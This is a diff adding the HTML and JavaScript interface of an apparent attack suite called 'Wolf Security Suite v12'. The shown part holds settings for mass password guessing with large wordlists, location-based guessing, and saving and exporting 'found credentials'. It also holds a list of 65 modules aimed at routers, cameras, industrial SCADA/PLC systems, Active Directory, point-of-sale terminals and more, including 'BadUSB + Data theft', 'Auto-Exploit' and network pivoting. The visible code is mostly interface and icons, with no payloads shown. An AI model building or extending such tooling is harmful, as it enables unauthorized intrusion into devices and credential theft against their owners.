+  <div class="subtitle">SECURITY SUITE • V12.0</div>
+  <div class="stats-bar">
+    <span>MODULES <b>65</b></span>
+    <span>PASSWORDS <b>650K</b></span>
+    <span>DICT <b>500K</b></span>
+    <span>ENGINES <b>100</b></span>
+    <span>CONTROLS <b>400+</b></span>
+  </div>
+  <div class="module-grid" id="moduleGrid"></div>
+</div>
+
+<!-- ═══════════════ SETTINGS PANEL ═══════════════ -->
+<div class="panel-view" id="view-settings">
+  <div class="back-btn" onclick="goHome()">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <path d="M19 12H5M12 19l-7-7 7-7"/>
+    </svg>
+  </div>
+  <div class="wrap">
+    <header>
+      <h1 class="page-title">
+        <div class="logo-sm ic-router">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5">
+            <circle cx="12" cy="12" r="3"/>
+            <path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/>
+          </svg>
+        </div>
+        SETTINGS
+      </h1>
+      <span class="badge">CONFIG</span>
+    </header>
+
+    <div class="card">
+      <h2><span class="num">1</span> ATTACK SETTINGS</h2>
+      <div class="setting-item">
+        <div class="label">TIMEOUT (ms)<small>Timeout per attempt</small></div>
+        <input id="optTimeout" type="number" value="800" min="200" max="15000">
+      </div>
+      <div class="setting-item">
+        <div class="label">MAX PASSWORDS<small>Max attempts per module</small></div>
+        <input id="optLimit" type="number" value="10000" min="100" max="10000">
+      </div>
+      <div class="setting-item">
+        <div class="label">PARALLEL<small>Concurrent workers (1-5)</small></div>
+        <input id="optParallel" type="number" value="3" min="1" max="5">
+      </div>
+      <div class="setting-item">
+        <div class="label">SMART LEVEL<small>Search engine depth</small></div>
+        <select id="optSmart" style="width:140px;padding:.35rem .5rem;font-size:.72rem">
+          <option value="1">1 - Basic (10k)</option>
+          <option value="2" selected>2 - Combos (10k+5k)</option>
+          <option value="3">3 - Deep (10k+20k)</option>
+          <option value="4">4 - Full (10k+50k)</option>
+        </select>
+      </div>
+      <div class="setting-item">
+        <div class="label">AUTO SKIP WRONG<small>Skip known-wrong passwords</small></div>
+        <div class="toggle on" id="toggleSkipWrong"></div>
+      </div>
+      <div class="setting-item">
+        <div class="label">SAVE SUCCESS<small>Auto-save found passwords</small></div>
+        <div class="toggle on" id="toggleSaveSuccess"></div>
+      </div>
+      <div class="setting-item">
+        <div class="label">USE DICTIONARY<small>Fallback to 500k dictionary</small></div>
+        <div class="toggle on" id="toggleDict"></div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2><span class="num">2</span> AI ENGINE</h2>
+      <div class="setting-item">
+        <div class="label">API KEY<small>OpenAI / custom</small></div>
+        <input id="aiKey" type="password" placeholder="sk-..." style="width:180px">
+      </div>
+      <div class="setting-item">
+        <div class="label">API URL<small>Endpoint</small></div>
+        <input id="aiUrl" type="text" value="https://api.openai.com/v1/chat/completions" style="width:180px">
+      </div>
+      <div class="setting-item">
+        <div class="label">MODEL<small>AI model name</small></div>
+        <input id="aiModel" type="text" value="gpt-4o-mini" style="width:180px">
+      </div>
+      <button id="btnSaveAi" class="ok" style="margin-top:10px;width:100%">💾 SAVE AI CONFIG</button>
+      <button id="btnTestAi" class="ghost" style="margin-top:8px;width:100%">🧪 TEST AI</button>
+    </div>
+
+    <div class="card">
+      <h2><span class="num">3</span> LOCATION SEARCH</h2>
+      <div class="setting-item">
+        <div class="label">GPS RADIUS<small>Search radius (meters)</small></div>
+        <input id="optRadius" type="number" value="500" min="100" max="5000" style="width:100px">
+      </div>
+      <div class="setting-item">
+        <div class="label">ENABLE GPS<small>Use location for passwords</small></div>
+        <div class="toggle on" id="toggleGps"></div>
+      </div>
+      <button id="btnTestGps" class="ghost" style="margin-top:10px;width:100%">📍 TEST LOCATION</button>
+    </div>
+
+    <div class="card">
+      <h2><span class="num">4</span> SAVED CREDENTIALS</h2>
+      <p class="hint">پسوردهای موفق پیدا شده در این بخش ذخیره می‌شوند</p>
+      <div id="savedCreds">
+        <div class="empty">No saved credentials yet</div>
+      </div>
+      <div class="row" style="margin-top:10px">
+        <button id="btnExportCreds" class="ghost">⬇ EXPORT</button>
+        <button id="btnClearCreds" class="danger">🗑 CLEAR</button>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2><span class="num">5</span> RESET</h2>
+      <div class="row">
+        <button id="btnClearWrong" class="ghost">CLEAR WRONG LIST</button>
+        <button id="btnResetAll" class="danger">RESET ALL</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ REPORTS PANEL ═══════════════ -->
+<div class="panel-view" id="view-reports">
+  <div class="back-btn" onclick="goHome()">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <path d="M19 12H5M12 19l-7-7 7-7"/>
+    </svg>
+  </div>
+  <div class="wrap">
+    <header>
+      <h1 class="page-title">
+        <div class="logo-sm ic-router">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5">
+            <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+            <polyline points="14 2 14 8 20 8"/>
+          </svg>
+        </div>
+        REPORTS
+      </h1>
+      <span class="badge">SAVED</span>
+    </header>
+
+    <div class="card">
+      <h2><span class="num">1</span> FOUND CREDENTIALS</h2>
+      <div id="reportsList">
+        <div class="empty">No credentials found yet</div>
+      </div>
+      <div class="row" style="margin-top:10px">
+        <button id="btnExportJson" class="ghost">⬇ JSON</button>
+        <button id="btnExportCsv" class="ghost">⬇ CSV</button>
+        <button id="btnClearReports" class="danger">🗑 CLEAR</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ MODULE PANELS CONTAINER ═══════════════ -->
+<div id="panelsContainer"></div>
+
+<!-- ═══════════════ BOTTOM NAV ═══════════════ -->
+<nav class="bottom-nav" id="bottomNav">
+  <button onclick="goHome()">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/>
+      <polyline points="9 22 9 12 15 12 15 22"/>
+    </svg>
+    HOME
+  </button>
+  <button onclick="openModule('reports')">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+      <polyline points="14 2 14 8 20 8"/>
+    </svg>
+    REPORTS
+  </button>
+  <button onclick="openModule('settings')">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <circle cx="12" cy="12" r="3"/>
+      <path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/>
+    </svg>
+    SETTINGS
+  </button>
+</nav>
+
+<div class="toast" id="toast"></div>
+</div>
+
+<script>
+/* ═══════════════════════════════════════════════════════════════
+   WOLF SECURITY SUITE v12 — JAVASCRIPT (Part B-1)
+   65 modules • 100 engines • 400+ controls
+   ═══════════════════════════════════════════════════════════════ */
+(function() {
+  "use strict";
+
+  const $ = (s) => document.querySelector(s);
+  const $$ = (s) => document.querySelectorAll(s);
+  const sleep = (ms) => new Promise(r => setTimeout(r, ms));
+  const escapeHtml = (s) => String(s).replace(/[&<>"']/g, c => ({
+    "&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"
+  }[c]));
+
+  function toast(msg, cls) {
+    const t = $("#toast");
+    t.textContent = msg;
+    t.className = "toast show " + (cls || "");
+    clearTimeout(toast._t);
+    toast._t = setTimeout(() => { t.className = "toast"; }, 2800);
+  }
+
+  function log(el, msg, cls) {
+    if (!el) return;
+    el.style.display = "block";
+    const d = document.createElement("div");
+    d.textContent = "[" + new Date().toLocaleTimeString("fa-IR") + "] " + msg;
+    if (cls) d.className = cls;
+    el.appendChild(d);
+    el.scrollTop = el.scrollHeight;
+  }
+
+  // ============ MATRIX RAIN ============
+  function initMatrix() {
+    const canvas = $("#matrixCanvas");
+    if (!canvas) return;
+    const ctx = canvas.getContext("2d");
+    function resize() { canvas.width = window.innerWidth; canvas.height = window.innerHeight; }
+    resize();
+    window.addEventListener("resize", resize);
+    const chars = "01アイウエオカキクケコサシスセソタチツテトナニヌネノ";
+    const fontSize = 14;
+    let columns = Math.floor(canvas.width / fontSize);
+    let drops = Array(columns).fill(1);
+    function draw() {
+      ctx.fillStyle = "rgba(0,0,0,.08)";
+      ctx.fillRect(0, 0, canvas.width, canvas.height);
+      ctx.fillStyle = "#00ff64";
+      ctx.font = fontSize + "px monospace";
+      for (let i = 0; i < drops.length; i++) {
+        const ch = chars[Math.floor(Math.random() * chars.length)];
+        ctx.fillText(ch, i * fontSize, drops[i] * fontSize);
+        if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+        drops[i]++;
+      }
+    }
+    setInterval(draw, 66);
+  }
+
+  // ============ 65 MODULES CONFIG ============
+  const MODULES = [
+    // ============ 30 BASE MODULES ============
+    { id: "wifi", icon: "ic-wifi", title: "Wi-Fi", desc: "Scan + 10K + Smart", type: "wifi", ports: [], scan: "wifi", test: "wifi", group: "شبکه" },
+    { id: "camera", icon: "ic-camera", title: "Camera", desc: "RTSP + PTZ + Snapshot", type: "camera", ports: [554,80,8000], scan: "camera", test: "camera", group: "دوربین" },
+    { id: "router", icon: "ic-router", title: "Router", desc: "Admin + 10K", type: "router", ports: [80,443,22,23], scan: "generic", test: "http", group: "شبکه" },
+    { id: "switch", icon: "ic-switch", title: "Switch", desc: "Network switch", type: "switch", ports: [22,23,80,443], scan: "generic", test: "http", group: "شبکه" },
+    { id: "firewall", icon: "ic-firewall", title: "Firewall", desc: "pfSense/Fortinet", type: "firewall", ports: [80,443,22], scan: "generic", test: "http", group: "شبکه" },
+    { id: "vpn", icon: "ic-vpn", title: "VPN", desc: "OpenVPN/WireGuard", type: "vpn", ports: [1194,500,4500], scan: "generic", test: "http", group: "شبکه" },
+    { id: "cctv", icon: "ic-cctv", title: "CCTV/DVR", desc: "Hikvision/Dahua", type: "cctv", ports: [80,8000,37777], scan: "generic", test: "http", group: "دوربین" },
+    { id: "ftp", icon: "ic-ftp", title: "FTP/SMB", desc: "File server", type: "ftp", ports: [21,22,445], scan: "generic", test: "ftp", group: "فایل" },
+    { id: "nas", icon: "ic-nas", title: "NAS", desc: "Synology/QNAP", type: "nas", ports: [5000,5001,8080], scan: "generic", test: "http", group: "فایل" },
+    { id: "cloud", icon: "ic-cloud", title: "Cloud", desc: "AWS/Azure/GCP", type: "cloud", ports: [443,80], scan: "generic", test: "http", group: "فایل" },
+    { id: "webpanel", icon: "ic-web", title: "Web Panel", desc: "phpMyAdmin/Jenkins", type: "webpanel", ports: [80,443,8080], scan: "web", test: "http", group: "وب" },
+    { id: "ssh", icon: "ic-ssh", title: "SSH", desc: "Terminal + exec", type: "ssh", ports: [22,2222,2200], scan: "generic", test: "ssh", group: "وب" },
+    { id: "database", icon: "ic-db", title: "Database", desc: "MySQL/PostgreSQL/Mongo", type: "database", ports: [3306,5432,27017,6379,1433], scan: "generic", test: "db", group: "وب" },
+    { id: "docker", icon: "ic-docker", title: "Docker/K8s", desc: "No-Auth detection", type: "docker", ports: [2375,2376,9000,6443], scan: "generic", test: "noauth", group: "وب" },
+    { id: "elastic", icon: "ic-elastic", title: "Elastic", desc: "Elasticsearch/Kibana", type: "elastic", ports: [9200,9300,5601], scan: "generic", test: "noauth", group: "وب" },
+    { id: "iot", icon: "ic-iot", title: "IoT/MQTT", desc: "MQTT + Device control", type: "iot", ports: [1883,8883,8123], scan: "generic", test: "mqtt", group: "IoT" },
+    { id: "smarthome", icon: "ic-smarthome", title: "Smart Home", desc: "Lamp/Switch control", type: "smarthome", ports: [80,443,6668], scan: "generic", test: "http", group: "IoT" },
+    { id: "tv", icon: "ic-tv", title: "Smart TV", desc: "Samsung/LG/Sony", type: "tv", ports: [80,443,8001], scan: "generic", test: "http", group: "IoT" },
+    { id: "ups", icon: "ic-ups", title: "UPS/Power", desc: "APC/Eaton", type: "ups", ports: [80,443,161], scan: "generic", test: "http", group: "IoT" },
+    { id: "scada", icon: "ic-scada", title: "SCADA/Modbus", desc: "PLC + Industrial", type: "scada", ports: [502,102,44818], scan: "generic", test: "http", group: "صنعتی" },
+    { id: "printer", icon: "ic-printer", title: "Printer", desc: "HP/Canon/Epson", type: "printer", ports: [80,443,515,631,9100], scan: "generic", test: "http", group: "صنعتی" },
+    { id: "voip", icon: "ic-voip", title: "VoIP/SIP", desc: "Extensions + PBX", type: "voip", ports: [5060,5061,5062], scan: "generic", test: "http", group: "VoIP" },
+    { id: "pbx", icon: "ic-pbx", title: "PBX", desc: "Mitel/Avaya/NEC", type: "pbx", ports: [80,443,5060], scan: "generic", test: "http", group: "VoIP" },
+    { id: "email", icon: "ic-email", title: "Email", desc: "SMTP/IMAP/POP3", type: "email", ports: [25,110,143,465,587,993,995], scan: "generic", test: "http", group: "ارتباطات" },
+    { id: "telnet", icon: "ic-telnet", title: "Telnet", desc: "Old devices", type: "telnet", ports: [23], scan: "generic", test: "http", group: "ارتباطات" },
+    { id: "snmp", icon: "ic-snmp", title: "SNMP", desc: "Community + OID", type: "snmp", ports: [161], scan: "generic", test: "snmp", group: "مدیریت" },
+    { id: "hotel", icon: "ic-hotel", title: "Hotel/Restaurant", desc: "Booking/POS", type: "hotel", ports: [80,443], scan: "generic", test: "http", group: "تجاری" },
+    { id: "billing", icon: "ic-billing", title: "Billing/POS", desc: "Cash register", type: "billing", ports: [80,443,9100], scan: "generic", test: "http", group: "تجاری" },
+    { id: "flipper", icon: "ic-flipper", title: "Flipper Zero", desc: "RFID/NFC/IR/SubGHz", type: "flipper", ports: [], scan: "flipper", test: "flipper", group: "سخت‌افزار" },
+    { id: "ipstatic", icon: "ic-ipstatic", title: "IP Static", desc: "Billboard/LED + Panel", type: "ipstatic", ports: [], scan: "ipstatic", test: "http", group: "سخت‌افزار" },
+
+    // ============ 10 MORE (was 37) ============
+    { id: "usb", icon: "ic-usb", title: "USB Auto-Collector", desc: "BadUSB + Data theft", type: "usb", ports: [], scan: "usb", test: "usb", group: "سخت‌افزار" },
+    { id: "ad", icon: "ic-ad", title: "Active Directory", desc: "LDAP + Kerberos", type: "ad", ports: [389,636,3268,88,445], scan: "generic", test: "ldap", group: "سازمانی" },
+    { id: "k8s", icon: "ic-k8s", title: "Kubernetes", desc: "K8s API/Dashboard", type: "k8s", ports: [6443,8443,10250,10255], scan: "generic", test: "k8s", group: "سازمانی" },
+    { id: "homeassistant", icon: "ic-homeassistant", title: "Home Assistant", desc: "HA + Node-RED", type: "homeassistant", ports: [8123,1880,1883], scan: "generic", test: "ha", group: "سازمانی" },
+    { id: "memcached", icon: "ic-memcached", title: "Memcached/CouchDB", desc: "No-Auth detection", type: "memcached", ports: [11211,5984,8086,9042], scan: "generic", test: "noauth", group: "سازمانی" },
+    { id: "adcs", icon: "ic-adcs", title: "ADCS/Certificate", desc: "Cert Services", type: "adcs", ports: [80,443,135], scan: "generic", test: "http", group: "سازمانی" },
+    { id: "tracker", icon: "ic-tracker", title: "Tracker", desc: "OSINT + GPS", type: "tracker", ports: [], scan: "tracker", test: "tracker", group: "ردیابی" },
+
+    // ============ 22 NEW MODULES ============
+    { id: "remote", icon: "ic-remote", title: "Remote Elite", desc: "IP Public + 23 features", type: "remote", ports: [], scan: "remote", test: "remote", group: "Remote" },
+    { id: "lock", icon: "ic-lock", title: "Lock Device", desc: "Lock/Change PW", type: "lock", ports: [], scan: "lock", test: "lock", group: "Remote" },
+    { id: "beacon", icon: "ic-beacon", title: "Beacon", desc: "Remote Access", type: "beacon", ports: [], scan: "beacon", test: "beacon", group: "Remote" },
+    { id: "networkmap", icon: "ic-networkmap", title: "Network Map", desc: "Visual Graph", type: "networkmap", ports: [], scan: "networkmap", test: "networkmap", group: "Remote" },
+    { id: "securityscore", icon: "ic-securityscore", title: "Security Score", desc: "Risk Assessment", type: "securityscore", ports: [], scan: "securityscore", test: "securityscore", group: "Remote" },
+    { id: "monitoring", icon: "ic-monitoring", title: "Monitoring", desc: "Continuous Watch", type: "monitoring", ports: [], scan: "monitoring", test: "monitoring", group: "Remote" },
+    { id: "backup", icon: "ic-backup", title: "Backup", desc: "Config Backup", type: "backup", ports: [], scan: "backup", test: "backup", group: "Remote" },
+    { id: "wifipro", icon: "ic-wifipro", title: "Wi-Fi Pro", desc: "Handshake + Hashcat", type: "wifipro", ports: [], scan: "wifipro", test: "wifipro", group: "Wi-Fi Pro" },
+    { id: "vpnpro", icon: "ic-vpnpro", title: "VPN Pro", desc: "VPN Management", type: "vpnpro", ports: [], scan: "vpnpro", test: "vpnpro", group: "Wi-Fi Pro" },
+    { id: "shodan", icon: "ic-shodan", title: "Shodan Scanner", desc: "Internet Device Search", type: "shodan", ports: [], scan: "shodan", test: "shodan", group: "اینترنت" },
+    { id: "censys", icon: "ic-censys", title: "Censys Scanner", desc: "Certificate Search", type: "censys", ports: [], scan: "censys", test: "censys", group: "اینترنت" },
+    { id: "mass", icon: "ic-mass", title: "Mass IP Scanner", desc: "Bulk IP Scan", type: "mass", ports: [], scan: "mass", test: "mass", group: "اینترنت" },
+    { id: "subdomain", icon: "ic-subdomain", title: "Subdomain Finder", desc: "Subdomain Discovery", type: "subdomain", ports: [], scan: "subdomain", test: "subdomain", group: "اینترنت" },
+    { id: "websecurity", icon: "ic-websecurity", title: "Web Security Scanner", desc: "100 Web Features", type: "websecurity", ports: [], scan: "websecurity", test: "websecurity", group: "Web" },
+    { id: "osint", icon: "ic-osint", title: "OSINT Elite", desc: "50 OSINT Features", type: "osint", ports: [], scan: "osint", test: "osint", group: "OSINT" },
+    { id: "breach", icon: "ic-breach", title: "Breach Monitor", desc: "Leak Check", type: "breach", ports: [], scan: "breach", test: "breach", group: "OSINT" },
+    { id: "socialgraph", icon: "ic-socialgraph", title: "Social Graph", desc: "Social Analysis", type: "socialgraph", ports: [], scan: "socialgraph", test: "socialgraph", group: "OSINT" },
+    { id: "digitalfootprint", icon: "ic-digitalfootprint", title: "Digital Footprint", desc: "Exposure Score", type: "digitalfootprint", ports: [], scan: "digitalfootprint", test: "digitalfootprint", group: "OSINT" },
+    { id: "exploit", icon: "ic-exploit", title: "Exploit Framework", desc: "CVE + Auto-Exploit", type: "exploit", ports: [], scan: "exploit", test: "exploit", group: "Advanced" },
+    { id: "pivot", icon: "ic-pivot", title: "Network Pivot", desc: "Pivot Tunnel", type: "pivot", ports: [], scan: "pivot", test: "pivot", group: "Advanced" },
+    { id: "advanced", icon: "ic-advanced", title: "Advanced Attack", desc: "SSRF/DNS/Injection", type: "advanced", ports: [], scan: "advanced", test: "advanced", group: "Advanced" },
+    { id: "ai", icon: "ic-ai", title: "AI Assistant", desc: "AI Chat + Auto-Pentest", type: "ai", ports: [], scan: "ai", test: "ai", group: "AI" },
+    { id: "automation", icon: "ic-automation", title: "Automation", desc: "Workflows", type: "automation", ports: [], scan: "automation", test: "automation", group: "AI" },
+    { id: "aireport", icon: "ic-aireport", title: "AI Report", desc: "Report Generator", type: "aireport", ports: [], scan: "aireport", test: "aireport", group: "AI" },
+    { id: "cloudscanner", icon: "ic-cloudscanner", title: "Cloud Scanner", desc: "AWS/Azure/GCP", type: "cloudscanner", ports: [], scan: "cloudscanner", test: "cloudscanner", group: "Cloud" }
+  ];
+
+  // ============ MODULE GRID RENDER (grouped) ============
+  function renderModuleGrid() {
+    const grid = $("#moduleGrid");
+    if (!grid) return;
+    const groups = {};
+    MODULES.forEach(m => {
+      if (!groups[m.group]) groups[m.group] = [];
+      groups[m.group].push(m);
+    });
+    
+    let html = "";
+    for (const [group, mods] of Object.entries(groups)) {
+      html += `<div class="module-section">${group}</div>`;
+      html += mods.map(m => `
+        <div class="module-card" onclick="openModule('${m.id}')">
+          <div class="status-dot"></div>
+          <div class="icon ${m.icon}">${getIconSvg(m.id)}</div>
+          <div class="title">${m.title}</div>
+          <div class="desc">${m.desc}</div>
+        </div>
+      `).join("");
+    }
+    grid.innerHTML = html;
+  }
+
+  // ============ SVG ICONS for all modules ============
+  function getIconSvg(id) {
+    const icons = {
+      wifi: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><circle cx="12" cy="20" r="1" fill="currentColor"/></svg>`,
+      camera: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linejoin="round"><path d="M23 7l-7 5 7 5V7z"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
+      router: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="14" width="20" height="8" rx="2"/><path d="M18 10V6M14 10V8M22 10V8"/></svg>`,
+      switch: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="8" width="20" height="10" rx="2"/><path d="M6 12h2M10 12h2M14 12h2M18 12h2"/></svg>`,
+      firewall: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M4 12h16M12 4v16"/></svg>`,
+      vpn: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
+      cctv: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M3 7l14-3 3 13-14 3z"/><circle cx="11" cy="12" r="2"/><path d="M3 14l-1 5h4"/></svg>`,
+      ftp: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>`,
+      nas: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="4" width="20" height="6" rx="1"/><rect x="2" y="14" width="20" height="6" rx="1"/><circle cx="18" cy="7" r="1" fill="currentColor"/><circle cx="18" cy="17" r="1" fill="currentColor"/></svg>`,
+      cloud: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M18 10h-1.26A8 8 0 1 0 9 20h9a5 5 0 0 0 0-10z"/></svg>`,
+      webpanel: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="3" width="20" height="18" rx="2"/><path d="M2 9h20M8 21V9"/></svg>`,
+      ssh: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>`,
+      database: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><ellipse cx="12" cy="5" rx="9" ry="3"/><path d="M3 5v14c0 1.66 4 3 9 3s9-1.34 9-3V5"/></svg>`,
+      docker: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="10" width="20" height="10" rx="2"/><path d="M8 10V6M12 10V4M16 10V6"/></svg>`,
+      elastic: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10"/><path d="M2 12h20"/></svg>`,
+      iot: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="4" y="4" width="16" height="16" rx="2"/><rect x="9" y="9" width="6" height="6"/><path d="M9 1v3M15 1v3M9 20v3M15 20v3M20 9h3M20 14h3M1 9h3M1 14h3"/></svg>`,
+      smarthome: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M9 18h6M10 22h4M12 2a7 7 0 0 0-4 12.7c.6.4 1 1 1 1.8V17h6v-.5c0-.8.4-1.4 1-1.8A7 7 0 0 0 12 2z"/></svg>`,
+      tv: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="3" width="20" height="14" rx="2"/><path d="M8 21h8M12 17v4"/></svg>`,
+      ups: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M13 2L3 14h7l-1 8 10-12h-7z"/></svg>`,
+      scada: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M3 9h18M3 15h18M9 3v18M15 3v18"/></svg>`,
+      printer: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="6 9 6 2 18 2 18 9"/><path d="M6 18H4a2 2 0 0 1-2-2v-5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2v5a2 2 0 0 1-2 2h-2"/><rect x="6" y="14" width="12" height="8"/></svg>`,
+      voip: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72c.13.96.36 1.9.7 2.81a2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45c.91.34 1.85.57 2.81.7A2 2 0 0 1 22 16.92z"/></svg>`,
+      pbx: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M8 8h8v8H8z"/></svg>`,
+      email: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/><polyline points="22,6 12,13 2,6"/></svg>`,
+      telnet: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M6 8l3 3-3 3M12 14h6"/></svg>`,
+      snmp: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="2"/><path d="M16.24 7.76a6 6 0 0 1 0 8.49M7.76 16.24a6 6 0 0 1 0-8.49"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14M4.93 19.07a10 10 0 0 1 0-14.14"/></svg>`,
+      hotel: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M3 21h18M5 21V7l7-4 7 4v14M9 9h2M9 13h2M9 17h2M13 9h2M13 13h2M13 17h2"/></svg>`,
+      billing: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M2 10h20M7 15h2M12 15h5"/></svg>`,
+      flipper: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2z"/><path d="M8 10l3 4M16 10l-3 4M12 12v6"/></svg>`,
+      ipstatic: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="4" width="20" height="14" rx="2"/><path d="M8 22h8M12 18v4M6 9h4M6 13h8"/></svg>`,
